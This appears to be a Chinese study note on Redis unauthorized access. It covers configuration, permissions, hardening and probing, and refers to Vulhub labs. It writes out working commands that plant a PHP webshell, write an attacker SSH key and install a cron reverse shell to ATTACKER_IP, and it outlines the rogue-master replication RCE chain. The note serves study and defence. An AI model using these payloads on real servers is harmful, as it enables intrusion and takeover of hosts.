class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br></pre></td><td class="code"><pre><span class="line">/                                (容器 rootfs，如 Debian 12 bookworm 或 Alpine)</span><br><span class="line">├── .dockerenv</span><br><span class="line">├── bin -&gt; usr/bin</span><br><span class="line">├── boot/                        (空)</span><br><span class="line">├── data/                        ★ redis 属主 (uid 999)，持久化数据目录</span><br><span class="line">│                                (VOLUME /data；挂载宿主机卷或命名卷)</span><br><span class="line">│   ├── dump.rdb                 (RDB 快照，SAVE/BGSAVE 生成)</span><br><span class="line">│   └── appendonly.aof           (仅开启 AOF 时存在)</span><br><span class="line">├── dev/  proc/  sys/            (虚拟文件系统)</span><br><span class="line">├── etc/</span><br><span class="line">│   ├── passwd, group, hosts, resolv.conf ...</span><br><span class="line">│   ├── redis/</span><br><span class="line">│   │   └── redis.conf           ★ 显式配置文件，属主 redis:redis，权限 640</span><br><span class="line">│   │                            (bind 127.0.0.1 或内网 IP、requirepass 强密码、</span><br><span class="line">│   │                             protected-mode yes、rename-command 禁高危、</span><br><span class="line">│   │                             dir /data、maxmemory 等)</span><br><span class="line">│   ├── apt/  dpkg/  init.d/  profile.d/  security/ ...</span><br><span class="line">│   └── (系统级配置)</span><br><span class="line">├── home/  media/  mnt/  opt/  srv/   (空)</span><br><span class="line">├── lib/  lib64/                 (系统动态库)</span><br><span class="line">├── root/                        (root 家目录；无 .ssh，或 .ssh 权限 700 且无 authorized_keys)</span><br><span class="line">│   ├── .bashrc</span><br><span class="line">│   └── .profile</span><br><span class="line">├── run/                         (仅 lock/, utmp；或 redis 的 pid 文件，若配置 pidfile)</span><br><span class="line">├── tmp/                         (1777 权限；不存放 Redis 持久化数据)</span><br><span class="line">├── usr/</span><br><span class="line">│   ├── bin/  sbin/  lib/  share/  (系统基础工具)</span><br><span class="line">│   └── local/</span><br><span class="line">│       └── bin/</span><br><span class="line">│           ├── redis-server</span><br><span class="line">│           ├── redis-cli</span><br><span class="line">│           ├── redis-benchmark</span><br><span class="line">│           ├── redis-check-rdb</span><br><span class="line">│           ├── redis-check-aof</span><br><span class="line">│           ├── redis-sentinel -&gt; redis-server</span><br><span class="line">│           ├── docker-entrypoint.sh   (校验配置 + gosu redis 降权 + exec redis-server /etc/redis/redis.conf)</span><br><span class="line">│           └── gosu                     (降权工具)</span><br><span class="line">└── var/</span><br><span class="line">    ├── backups/  cache/  lib/  local/  spool/  tmp/</span><br><span class="line">    ├── lib/                     (apt/dpkg/systemd 等系统数据，不含 Redis 数据)</span><br><span class="line">    └── log/                     (系统日志；Redis 日志可走 stdout 或 logfile /var/log/redis/redis.log)</span><br></pre></td></tr></table></figure>
+
+<p>Vulhub 下的目录结构示意图：见下：<code>Vulhub：4-unacc#利用方式</code></p>
+<h2 id="Redis-需要了解的配置文件"><a href="#Redis-需要了解的配置文件" class="headerlink" title="Redis 需要了解的配置文件"></a>Redis 需要了解的配置文件</h2><p><a target="_blank" rel="noopener" href="https://blog.csdn.net/m0_64284147/article/details/125138279">Redis 配置详解：持久化、安全性与性能优化-CSDN博客</a></p>
+<ul>
+<li>bind，作用：指定本机监听 IP。<code>bind 127.0.0.1</code> 仅本地访问；<code>bind 0.0.0.0</code> 监听全部网卡，外部网络可达。</li>
+<li>port，作用：监听端口，默认 <code>6379</code>。</li>
+<li>protected-mode，作用：保护模式（3.2.0 之后才有），默认开启；<code>protected-mode no</code> 关闭保护模式，风险上升。</li>
+<li>requirepass，作用：设置全局连接密码，为空则无密码认证。Redis 6+ 更推荐 ACL。</li>
+<li><strong>dir，作用：持久化工作目录，RDB、AOF 文件存放位置。可用 <code>CONFIG SET dir</code> 修改</strong></li>
+<li>dbfilename，作用：RDB 快照文件名，默认 <code>dump.rdb</code>。</li>
+<li>appendonly，作用：是否开启 AOF 持久化，<code>yes</code> 开启、<code>no</code> 关闭。</li>
+<li>appendfilename，作用：AOF 文件名称。</li>
+<li>daemonize，作用：是否后台守护进程运行，<code>yes</code> 后台运行。</li>
+<li>pidfile，作用：存放进程 PID 的文件路径。</li>
+<li>logfile，作用：日志文件路径。</li>
+<li>maxmemory，作用：内存最大上限。</li>
+<li>save，作用：RDB 自动快照触发条件，例如 <code>save 60 100</code> 代表 60 秒内有 100 次写操作就自动快照。</li>
+<li>aclfile，作用（Redis 6+）：加载外部 ACL 权限文件。</li>
+</ul>
+<blockquote>
+<p>bind 参数 Vulhub 里是写好的，要改的话可以在启动命令追加参数，例如 <code>redis-server --bind 0.0.0.0 --protected-mode no</code>；物理机配置的话直接改即可。</p>
+</blockquote>
+<p><strong>理解：</strong>Redis 工作时，用 <code>CONFIG SET &lt;dir&gt;</code> 修改 dir 字段，这里改的是 Redis 后续持久化落盘的目标目录，比如在一定的前提下可改为 Web 服务的 <code>/var/www/html</code>，但这个改变：</p>
+<ul>
+<li><strong>只存在于内存中</strong>，Redis 重启后就失效</li>
+<li>**不会写回 <code>redis.conf</code>**，除非你额外执行 <code>CONFIG REWRITE</code></li>
+<li>影响的是<strong>持久化行为</strong>（RDB 的 <code>SAVE</code>&#x2F;<code>BGSAVE</code>、AOF 的路径等），而不是进程的 “当前工作目录”（cwd）</li>
+</ul>
+<p>那么如果能改的话就相当于 Redis 能<strong>控制 Web 目录（自己目录之外的文件）</strong>，所以能改是有前提的，见下一节。</p>
+<hr>
+<h1 id="Redis-权限相关"><a href="#Redis-权限相关" class="headerlink" title="Redis 权限相关"></a>Redis 权限相关</h1><p>Redis 进程一般是如何造成对 Web 目录等外部目录有读写权限的？<strong>这也是未授权的核心：</strong></p>
+<h2 id="Redis-正常的权限"><a href="#Redis-正常的权限" class="headerlink" title="Redis 正常的权限"></a>Redis 正常的权限</h2><p>在常规部署下，Redis 通常以 <code>redis</code> 或 <code>nobody</code> 等专用独立的低权限用户运行，不会专门配置为对 Web 目录有写权限。能写哪里完全由等<strong>文件系统权限位</strong>决定，只能操作运行用户有写权限的目录。工作目录、<code>/tmp</code>、日志目录是其中最常见的几类。</p>
+<p>被赋予正常 Redis 用户等级的读写权限的文件一般情况如下，这里如果权限配置不当，Redis 甚至无法启动或写入 RDB 文件，日志会报 <code>Permission denied</code>：</p>
+<ul>
+<li><strong>自己的数据目录</strong>（工作目录，如 <code>/var/lib/redis</code>）：归 <code>redis</code> 用户所有，可写。</li>
+<li>**<code>/tmp</code>**：系统级临时目录，通常权限为 <code>1777</code>（粘滞位，所有用户可写），所以任何用户都能在里面创建文件，Redis 也不例外。</li>
+<li><strong>日志目录</strong>：如果日志文件由 <code>redis</code> 用户创建或该目录对其可写，就能写日志。</li>
+</ul>
+<h2 id="权限配置不当"><a href="#权限配置不当" class="headerlink" title="权限配置不当"></a>权限配置不当</h2><p>Redis 能实现对其他目录文件读写，往往是因为部署不规范（如以 root 运行）或人为放宽了权限。在现实中通常通过以下方式达成：</p>
+<ul>
+<li>Redis  root 身份运行：这是最危险也最“方便”的情况。如果<strong>管理员直接用 root 启动 Redis</strong>，进程就继承了 root 的权限，自然可以写入任何目录（包括 Web 根目录和 <code>/root/.ssh</code>，以及能写 cron 任务）。<ul>
+<li>这正是写 WebShell、写 SSH 公钥、写 cron 任务这几条利用链能够成立的核心前提。</li>
+</ul>
+</li>
+<li>人为赋予写权限：管理员可能为了让 Redis 能写入某个目录，执行了 <code>chown</code> 或 <code>chmod</code> （<code>chmod 777 /var/www/html</code>）将 Web 目录的权限开放给了 Redis 运行用户，或 Web 用户和 Redis 用户被设成同一个。这属于不规范的配置。</li>
+<li>容器或特殊环境：某些容器镜像或一键部署脚本可能以高权限运行 Redis，或者将 Web 目录挂载为可写。</li>
+</ul>
+<h3 id="PS：如何用信息查询命令判断是否有写权限？"><a href="#PS：如何用信息查询命令判断是否有写权限？" class="headerlink" title="PS：如何用信息查询命令判断是否有写权限？"></a>PS：如何用信息查询命令判断是否有写权限？</h3><p>没有任何一条 Redis 命令能直接返回“当前进程对某个目录是否有写权限”。只能通过“查看当前配置 + 尝试写入 + 观察报错”来间接判断。</p>
+<p><strong>A、</strong>先看当前落盘路径：</p>
+<ul>
+<li>CONFIG GET dir</li>
+<li>CONFIG GET dbfilename<ul>
+<li>告诉你 Redis 当前把 RDB 文件写在哪里。如果 <code>dir</code> 指向的目录本身对 Redis 进程可写（否则 Redis 早就无法持久化了），说明<strong>至少这个目录是可写的</strong>。但这不等于 Web 目录可写。</li>
+</ul>
+</li>
+</ul>
+<p><strong>B、</strong>用 <code>CONFIG SET</code> 试探目标目录，实际尝试把 <code>dir</code> 改过去：</p>
+<ul>
+<li>CONFIG SET dir &#x2F;var&#x2F;www&#x2F;html<ul>
+<li>返回 <code>+OK</code>：说明 Redis 接受了这个配置，但<strong>不代表进程一定对这个目录有写权限</strong>（Redis 可能只是改了内存中的配置值，真正落盘时才会失败）。</li>
+<li>返回错误（如 <code>ERR Changing directory: Permission denied</code>）：直接说明<strong>没有写权限</strong>。</li>
+</ul>
+</li>
+</ul>
+<p><strong>C、</strong>最终确认：执行 <code>SAVE</code> 看是否报错；改完 <code>dir</code> 后，必须触发一次落盘：</p>
+<ul>
+<li>SET testkey “test”</li>
+<li>SAVE<ul>
+<li>返回 <code>+OK</code>：说明 RDB 文件成功写入了目标目录，<strong>写权限确认存在</strong>。</li>
+<li>返回 <code>ERR</code>（常见如 <code>Permission denied</code> 或 <code>MISCONF</code>）：写权限不足，或持久化被其他配置阻止。</li>
+</ul>
+</li>
+</ul>
+<p>如果出现 <code>MISCONF Redis is configured to save RDB snapshots...</code>，可以先执行 <code>CONFIG SET stop-writes-on-bgsave-error no</code> 再重试 <code>SAVE</code>。</p>
+<blockquote>
+<p>PS：哪天单独熟悉一下 Linux 的命令以及文件结构。</p>
+</blockquote>
+<hr>
+<h1 id="Redis-未授权访问"><a href="#Redis-未授权访问" class="headerlink" title="Redis 未授权访问"></a>Redis 未授权访问</h1><h3 id="漏洞本质"><a href="#漏洞本质" class="headerlink" title="漏洞本质"></a>漏洞本质</h3><p>Redis 未授权访问（Redis Unauthorized Access）漏洞本质上是一种<strong>安全配置问题</strong>，而非 Redis 软件本身的代码缺陷。Redis 默认监听 <code>0.0.0.0:6379</code>（即所有网络接口），且默认不启用密码认证。如果服务器有公网 IP 且未配置防火墙规则，任何能连通 6379 端口的人都可以直接操作 Redis，无需任何凭据。</p>
+<blockquote>
+<p>老版本 Redis 协议本身是明文、无状态、连接即执行命令；默认不设密码，鉴权靠部署者自己配置 requirepass。</p>
+</blockquote>
+<h3 id="产生条件"><a href="#产生条件" class="headerlink" title="产生条件"></a>产生条件</h3><p>漏洞的产生需要同时满足两个关键条件：</p>
+<ol>
+<li>**Redis 绑定在 <code>0.0.0.0:6379</code>**，且没有防火墙规则限制访问来源，直接暴露在公网或较大的网络环境中。</li>
+<li><strong>没有设置密码认证</strong>（<code>requirepass</code> 为空），攻击者可以免密码远程登录。</li>
+</ol>
+<blockquote>
+<p>除此之外，还有：</p>
+<ul>
+<li><strong>认证弱 &#x2F; 弱口令</strong> 虽然开了密码，但密码简单，攻击者爆破成功。很多资料也会把它归为广义未授权风险，但严格来说属于弱口令，不是完全没有认证。</li>
+<li><strong>保护模式被绕过</strong> 版本 ≥3.2.0 默认保护模式开启，仅本地访问；但管理员改了 <code>bind</code>、手动关闭保护模式，或者在某些网络场景下绕过限制，造成外部访问。</li>
+<li><strong>ACL 配置不当（Redis 6+）</strong> 配置了 ACL，但权限放得太大，允许任意客户端连接、允许 <code>CONFIG</code>、<code>MODULE</code>、写文件等高风险操作，相当于变相未授权。（Redis 6 之前也没有 ACL 用户体系）</li>
+</ul>
+</blockquote>
+<h3 id="主要危害"><a href="#主要危害" class="headerlink" title="主要危害"></a>主要危害</h3><p>攻击者一旦连接上未授权的 Redis 服务，可以造成多层面的破坏：</p>
+<ul>
+<li>敏感信息泄露：执行 <code>KEYS *</code> 查看所有键，获取业务数据、用户会话、缓存内容等。</li>
+<li>数据破坏：执行 <code>FLUSHALL</code> 或 <code>FLUSHDB</code> 清空全部数据，导致业务中断。</li>
+<li><strong>写入 SSH 公钥获取服务器权限</strong>：这是最经典的利用方式。攻击者利用 Redis 的 <code>CONFIG SET</code> 命令修改数据目录和持久化文件名，将 SSH 公钥写入目标服务器的 <code>/root/.ssh/authorized_keys</code> 文件。如果 Redis 以 root 身份运行，攻击者随后即可用对应私钥直接 SSH 登录服务器。</li>
+<li><strong>写入 WebShell 或恶意模块</strong>：如果 Redis 对 Web 目录有写入权限，可写入恶意脚本；也可通过 <code>MODULE LOAD</code> 加载恶意动态库。</li>
+<li><strong>主从复制攻击</strong>：攻击者通过 <code>SLAVEOF</code> 命令将受害 Redis 变为自己的从节点，利用主从同步机制清空本地数据或加载恶意内容。有案例显示，暴露在公网的 Redis 实例被自动化脚本反复执行 <code>SLAVEOF</code>，导致数据每日被清空。</li>
+</ul>
+<h3 id="修复与加固建议"><a href="#修复与加固建议" class="headerlink" title="修复与加固建议"></a>修复与加固建议</h3><p>防护核心是“不暴露、要认证、限权限”：</p>
+<ul>
+<li><strong>绑定本地或内网地址</strong>：在 <code>redis.conf</code> 中设置 <code>bind 127.0.0.1</code> 或仅绑定内网网卡 IP。</li>
+<li><strong>设置强密码认证</strong>：配置 <code>requirepass</code> 为高强度密码。</li>
+<li><strong>配置防火墙或安全组</strong>：仅允许可信 IP 访问 6379 端口。</li>
+<li><strong>禁用或重命名高危命令</strong>：通过 <code>rename-command</code> 将 <code>FLUSHALL</code>、<code>CONFIG</code>、<code>SLAVEOF</code>、<code>EVAL</code> 等命令重命名或禁用。</li>
+<li><strong>以低权限账户运行</strong>：避免使用 root 启动 Redis。</li>
+<li><strong>修改默认端口</strong>：降低被自动化扫描器命中的概率。</li>
+</ul>
+<hr>
+<h1 id="利用方式与探测"><a href="#利用方式与探测" class="headerlink" title="利用方式与探测"></a>利用方式与探测</h1><h2 id="常见利用方式"><a href="#常见利用方式" class="headerlink" title="常见利用方式"></a>常见利用方式</h2><p>拿到未授权访问后，攻击面通常分两层：<strong>数据层</strong>（读&#x2F;写缓存，泄露 session、Token、用户数据、业务配置）和<strong>主机层</strong>（借助 Redis 的落盘&#x2F;同步能力实现写文件甚至 RCE）。</p>
+<h3 id="常见利用方式-1"><a href="#常见利用方式-1" class="headerlink" title="常见利用方式"></a>常见利用方式</h3><p><strong>1、信息泄露</strong></p>
+<ul>
+<li>原理：<code>KEYS *</code> &#x2F; <code>SCAN</code> &#x2F; <code>GET</code> 读取缓存内容。</li>
+<li>前提条件：直接可用。</li>
+<li>危害&#x2F;风险：泄露业务数据、会话凭据；大量 <code>KEYS *</code> 会阻塞单线程 Redis。</li>
+</ul>
+<p><strong>2、写 WebShell（写文件）</strong></p>
+<ul>
+<li>原理：<code>CONFIG SET dir &lt;web根&gt;</code> + <code>dbfilename &lt;x.php&gt;</code> + <code>SET key &quot;&lt;?php ...?&gt;&quot;</code> + <code>SAVE</code>，RDB 二进制文件中夹带代码（需用换行&#x2F;特殊键值构造）。</li>
+<li>前提条件：知道 Web 目录、Redis 进程有写权限、目标为 php&#x2F;asp 等能容忍前缀垃圾的解析方式。</li>
+<li>危害&#x2F;风险：直接 getshell；写操作属破坏性。</li>
+</ul>
+<p><strong>3、写 SSH 公钥</strong></p>
+<ul>
+<li>原理：同上，把 <code>authorized_keys</code> 写进 <code>/root/.ssh/</code>。</li>
+<li>前提条件：Redis 以 root 运行、目标开放密钥登录。</li>
+<li>危害&#x2F;风险：直接登录主机。</li>
+</ul>
+<p><strong>4、写计划任务（cron）</strong></p>
+<ul>
+<li>原理：写 <code>/var/spool/cron/root</code>（CentOS）或 <code>/var/spool/cron/crontabs/root</code>（Debian）实现反弹。</li>
+<li>前提条件：root 权限运行。</li>
+<li>危害&#x2F;风险：RCE。</li>
+</ul>
+<p><strong>5、主从复制 RCE</strong></p>
+<ul>
+<li>原理：Redis 4.x&#x2F;5.x 通过 <code>SLAVEOF</code>&#x2F;<code>REPLICAOF</code> 指向攻击者伪造的恶意 Redis 主库，同步恶意模块后 <code>MODULE LOAD</code> 加载。</li>
+<li>前提条件：版本 4.x&#x2F;5.x、目标能主动连回攻击者的伪造主库（本机出口为内网 NAT，回连困难，通常需要公网 VPS）。</li>
+<li>危害&#x2F;风险：完整 RCE，是 Redis 未授权最常被引用的高危链。</li>
+</ul>
+<p><strong>6、SSRF 打通内网 Redis</strong></p>
+<ul>
+<li>原理：不是直接暴露，而是 Web 应用 SSRF + <code>gopher://</code> 拼接 Redis 协议去操作内网 6379；老版本 Redis 还可用 <code>dict://</code>。</li>
+<li>前提条件：存在 SSRF 点、内网 Redis 无认证。</li>
+<li>危害&#x2F;风险：内网横向，需 SSRF 前置。</li>
+</ul>
+<p><strong>7、拒绝服务</strong></p>
+<ul>
+<li>原理：<code>FLUSHALL</code>、<code>CONFIG SET</code> 改参数、写满磁盘等。</li>
+<li>前提条件：直接可用。</li>
+<li>危害&#x2F;风险：业务中断，高风险。</li>
+</ul>
+<blockquote>
+<p><strong>回顾</strong>：<code>gopher://</code> 是一种能构造任意 TCP 载荷的协议，常被用来 “拼装” Redis 命令绕过直接连接限制。</p>
+</blockquote>
+<h2 id="不同版本的重要边界"><a href="#不同版本的重要边界" class="headerlink" title="不同版本的重要边界"></a>不同版本的重要边界</h2><ul>
+<li><strong>&lt; 3.2</strong>：无 protected-mode，默认全接口无认证，最容易中招。</li>
+<li><strong>3.2 ~ 5.x</strong>：有 protected-mode（无密码且非本地绑定时拒绝连接），但配置不当仍可打；主从复制 RCE 主要针对 4.x&#x2F;5.x。</li>
+<li>**6.0+**：引入 ACL（多用户&#x2F;细粒度权限），并非默认安全，但攻击面受配置影响。</li>
+<li><strong>7.x</strong>：ACL 更完善，同时修复了部分旧链路，主从复制加载模块的方式在新版本受限制。</li>
+</ul>
+<blockquote>
+<p><strong>解释</strong>：protected-mode 是 Redis 3.2 引入的保护模式，当 Redis 未设密码且监听非本地地址时，会拒绝外部连接；ACL（Access Control List）是 Redis 6.0 引入的多用户权限体系，可对每个用户精细控制可执行的命令和可访问的键。</p>
+</blockquote>
+<h2 id="低风险探测-识别手段（授权范围内）"><a href="#低风险探测-识别手段（授权范围内）" class="headerlink" title="低风险探测 &#x2F; 识别手段（授权范围内）"></a>低风险探测 &#x2F; 识别手段（授权范围内）</h2><p>按 “是否发包、是否改状态” 两个轴看，以下属于<strong>只读探测或无状态探测</strong>，但仍应在授权范围内做：</p>
+<p>1、<strong>端口发现</strong>：低速率扫 6379（或 16379 集群端口）。</p>
+<p>2、<strong>协议探活</strong>：建立 TCP 连接后直接发 <code>PING</code> 或看 banner；不要用 nmap 的 <code>-sV</code> 高频探测选项加压目标。无密码连接，PING 返回 PONG。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">$ redis-cli -h &lt;ip&gt; -p 6379</span><br><span class="line">&lt;ip&gt;:6379&gt; PING</span><br><span class="line">PONG    <span class="comment"># Server</span></span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<ul>
+<li><code>redis-cli</code> 是 Redis 自带的客户端工具，用来连接 Redis 服务、发送 Redis 命令。<ul>
+<li><code>-h </code>：指定目标主机 IP，例如 <code>-h 192.168.1.100</code>；不加 <code>-h</code> 默认就是 <code>127.0.0.1</code>。</li>
+<li><code>-p 6379</code>：指定 Redis 监听端口；不加 <code>-p</code> 默认就是 6379。</li>
+</ul>
+</li>
+<li>执行成功后，会进入交互控制台，提示符类似：<code>192.168.1.100:6379&gt;</code></li>
+</ul>
+<p>在上文中我们了解，Redis 是基于 TCP 的协议不是 HTTP协议，所以我们要有一个客户端工具去连接，和 SSH 是一个道理。</p>
+</blockquote>
+<p>如果返回 <code>DENIED Redis is running in protected mode...</code>，说明有保护模式，属于已防护而非未授权，需要区分。</p>
+<p>3、<strong>读状态命令</strong>：<code>PING</code>、<code>INFO server</code>（取版本）、<code>CONFIG GET dir</code>（只读查看路径）、<code>CONFIG GET requirepass</code>（通常为空）等。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">&lt;ip&gt;:6379&gt; INFO server</span><br><span class="line">redis_version:5.0.7    <span class="comment"># Server</span></span><br><span class="line">...</span><br></pre></td></tr></table></figure>
+
+<p>注意：</p>
+<ul>
+<li>这些命令虽不改数据，但会出现在目标日志&#x2F;监控里；</li>
+<li><code>KEYS *</code> 属高开销命令，不要在大实例上跑；</li>
+<li><code>INFO</code> 里能看到 <code>connected_clients</code>(客户端列表)、<code>role:master/slave</code>、<code>redis_version</code>、配置、内存等信息，足以判断版本与是否在跑复制。</li>
+</ul>
+<p>4、<strong>判定四态</strong>：</p>
+<ul>
+<li>能无密码执行 <code>PING</code>&#x2F;<code>INFO</code> → <strong>已证实未授权访问</strong>；</li>
+<li>返回 <code>NOAUTH Authentication required</code> → <strong>有密码</strong>，转向弱口令方向；</li>
+<li>返回 <code>DENIED ... protected mode</code> &#x2F; 连接被拒绝 → <strong>保护模式或防火墙拦截</strong>，已排除直接未授权（除非结合 SSRF）；</li>
+<li>超时&#x2F;无响应 → <strong>未开放或被过滤</strong>，记录依据后排除。</li>
+</ul>
+<p>5、<strong>带外&#x2F;回连类验证</strong>（主从复制 RCE 等）需要向目标发送会建立出站连接的负载，属于<strong>主动利用 + 可能产生大量日志的高风险动作</strong>，必须先申请授权；技术上也需要额外中转。</p>
+<blockquote>
+<p><strong>解释</strong>：”判定四态” 是把探测结果归入四种结论，避免误判；”带外&#x2F;回连” 指目标主动连接攻击者控制的服务器，这类动作会留下明显的出站连接记录，风险等级远高于只读探测。</p>
+</blockquote>
+<hr>
+<h1 id="写入文件的利用方式："><a href="#写入文件的利用方式：" class="headerlink" title="写入文件的利用方式："></a>写入文件的利用方式：</h1><p>核心原语都是利用 Redis 自身的提供的 config 命令，进行写文件操作：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">CONFIG SET <span class="built_in">dir</span> &lt;存在的目录&gt;</span><br><span class="line">CONFIG SET dbfilename &lt;文件名&gt;</span><br><span class="line">SET &lt;key&gt; &lt;内容&gt;</span><br><span class="line">SAVE</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>CONFIG SET dir &lt;存在的目录&gt;</code><ul>
+<li>作用：修改 Redis 持久化工作目录，后续 RDB 文件会保存到这个目录。</li>
+<li>前提：路径是<strong>Redis 进程有权限访问、存在的目录</strong>（比如 <code>/tmp</code>）；高版本 Redis 会限制修改这个配置。</li>
+</ul>
+</li>
+<li><code>CONFIG SET dbfilename &lt;文件名&gt;</code><ul>
+<li>作用：设置 RDB 快照文件的名字。</li>
+<li>组合上一条：最终文件路径 &#x3D; <code>dir + &quot;/&quot; + dbfilename</code>。</li>
+</ul>
+</li>
+<li><code>SET &lt;key&gt; &lt;内容&gt;</code><ul>
+<li>作用：往 Redis 里写入一条键值对。</li>
+<li>原理：RDB 保存的是 Redis 内存数据，必须有数据，SAVE 才会把内容落盘到上面指定的文件。你想写到文件里的 payload 就放在这里。</li>
+</ul>
+</li>
+<li><code>SAVE</code><ul>
+<li>作用：阻塞式触发一次 RDB 持久化，立刻将内存数据写入刚才配置好的 <code>dir/dbfilename</code>。</li>
+<li>对比：<code>BGSAVE</code> 是后台异步保存，实验用 <code>SAVE</code> 更直观，方便立刻验证结果。</li>
+</ul>
+</li>
+</ul>
+<p><strong>注意：</strong>后面 Redis 会把内容以 RDB 二进制格式写入磁盘。RDB 头部的垃圾字节会出现在文件开头；只有 PHP 解释器会把它当成普通输出，因此只有 PHP 类 webshell 对 RDB 前缀有方式容忍，JSP、ASP 类 webshell 基本无法使用。</p>
+<h2 id="写-Webshell"><a href="#写-Webshell" class="headerlink" title="写 Webshell"></a>写 Webshell</h2><p>最最最最 基础的前提是需要<strong>有一个 Web 程序</strong>，还要满足：</p>
+<ul>
+<li>知道 Web 目录的绝对路径（如 <code>/var/www/html</code>）；</li>
+<li>Redis 进程对该目录有写权限（通常意味着 Redis 以 root 或 Web 用户身份运行）；</li>
+<li>目标 Web 服务能解析你写入的文件类型（PHP&#x2F;ASP 等），且能容忍 RDB 二进制前缀垃圾。</li>
+</ul>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">CONFIG SET <span class="built_in">dir</span> /var/www/html</span><br><span class="line">CONFIG SET dbfilename shell.php</span><br><span class="line">SET shell <span class="string">&quot;&lt;?php @eval(<span class="variable">$_POST</span>[&#x27;cmd&#x27;]); ?&gt;&quot;</span></span><br><span class="line">SAVE</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>Web 目录之所以特殊，是因为它被 Web 服务（Nginx&#x2F;Apache&#x2F;IIS）配置为<strong>文档根目录</strong>，并且该目录下的特定扩展名（<code>.php</code>、<code>.asp</code>、<code>.jsp</code> 等）会被对应的脚本引擎解析执行。你写入一个 <code>.php</code> 文件，HTTP 请求它时，PHP 引擎会执行其中的代码，而不是把文件内容原样返回。这是 WebShell 能”活”起来的根本。</p>
+<p>如果写到一个普通目录（比如 <code>/tmp</code>），文件确实存在，但没有 Web 服务会去解析它，它只是一个静态文件。你无法通过 HTTP 触发其中的代码执行，也就无法形成”Shell”。</p>
+</blockquote>
+<h2 id="写-SSH-公钥"><a href="#写-SSH-公钥" class="headerlink" title="写 SSH 公钥"></a>写 SSH 公钥</h2><p>在攻击机上运行 ssh-keygen -t rsa 生成密钥对，然后：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">CONFIG SET <span class="built_in">dir</span> /root/.ssh</span><br><span class="line">CONFIG SET dbfilename authorized_keys</span><br><span class="line">SET pub <span class="string">&quot;\n\nssh-rsa AAAA...攻击者公钥... attacker\n\n&quot;</span></span><br><span class="line">SAVE</span><br></pre></td></tr></table></figure>
+
+<p>前提：Redis 以 root 用户运行（否则写不了 <code>/root/.ssh</code>）、<code>/root/.ssh</code> 目录已经存在（Redis 不能创建目录）、目标运行 sshd 并允许公钥登录，并且默认允许 root 登录。<br>注意：Redis 一般没有任意文件读取能力，所以拿不到对方的私钥；“利用公钥私钥” 指的是写入我方公钥，再使用我方本地私钥登录。</p>
+<h2 id="写-crontab-反弹"><a href="#写-crontab-反弹" class="headerlink" title="写 crontab 反弹"></a>写 crontab 反弹</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">CONFIG SET <span class="built_in">dir</span> /var/spool/cron        <span class="comment"># CentOS</span></span><br><span class="line">CONFIG SET <span class="built_in">dir</span> /var/spool/cron/crontabs  <span class="comment"># Debian/Ubuntu</span></span><br><span class="line">CONFIG SET dbfilename root</span><br><span class="line">SET cron <span class="string">&quot;\n\n* * * * * /bin/bash -c &#x27;bash -i &gt;&amp; /dev/tcp/ATTACKER_IP/PORT 0&gt;&amp;1&#x27;\n\n&quot;</span></span><br><span class="line">SAVE</span><br></pre></td></tr></table></figure>
+
+<p>前提：Redis 以 root 用户运行，cron 目录已经存在，并且 crond 正在运行。</p>
+<hr>
+<h1 id="主从复制-RCE"><a href="#主从复制-RCE" class="headerlink" title="主从复制 RCE"></a>主从复制 RCE</h1><p>主从复制也是 Redis 的核心特点之一。</p>
+<p>Redis 主从复制 RCE 是一种利用 Redis 复制机制加载恶意共享库（<code>.so</code> 文件）从而执行系统命令的攻击方式。它主要影响 Redis 4.x 及 5.0.5 之前的版本，在未授权访问或凭据泄露的前提下，攻击者无需依赖 Web 目录写权限即可获得完整的命令执行能力。</p>
+<h2 id="核心原理"><a href="#核心原理" class="headerlink" title="核心原理"></a>核心原理</h2><p>Redis 支持主从复制：从节点（slave）会连接主节点（master），并通过全量同步（<code>FULLRESYNC</code>）接收主节点发来的 RDB 快照文件。攻击者利用这一点，搭建一个恶意的“主节点”（rogue server），诱导目标 Redis 执行 <code>SLAVEOF</code> 命令指向自己。在同步过程中，恶意主节点不发送正常的 RDB 数据，而是将编译好的恶意 <code>.so</code> 模块伪装成 RDB 文件发送给目标。目标 Redis 会将其落盘到指定路径，随后攻击者通过 <code>MODULE LOAD</code> 命令加载该模块，模块中注册的命令（如 <code>system.exec</code>）即可执行任意系统命令。</p>
+<h2 id="利用链条（以经典-exp-so-为例）"><a href="#利用链条（以经典-exp-so-为例）" class="headerlink" title="利用链条（以经典 exp.so 为例）"></a>利用链条（以经典 <code>exp.so</code> 为例）</h2><p>整个流程可以拆解为以下几个关键步骤：</p>
+<ol>
+<li><strong>设置落盘路径与文件名</strong>：攻击者先通过 <code>CONFIG SET dir /tmp/</code> 和 <code>CONFIG SET dbfilename exp.so</code>，让目标 Redis 将后续同步过来的“RDB 文件”写入 <code>/tmp/exp.so</code>。</li>
+<li><strong>指向恶意主节点</strong>：执行 <code>SLAVEOF &lt;攻击者IP&gt; &lt;端口&gt;</code>，目标 Redis 随即作为从节点向恶意主节点发起复制请求。</li>
+<li><strong>投递恶意模块</strong>：恶意主节点在 <code>PSYNC</code> 握手后，将 <code>.so</code> 文件的原始字节流作为 RDB 快照发送。目标 Redis 将其保存为 <code>/tmp/exp.so</code>。</li>
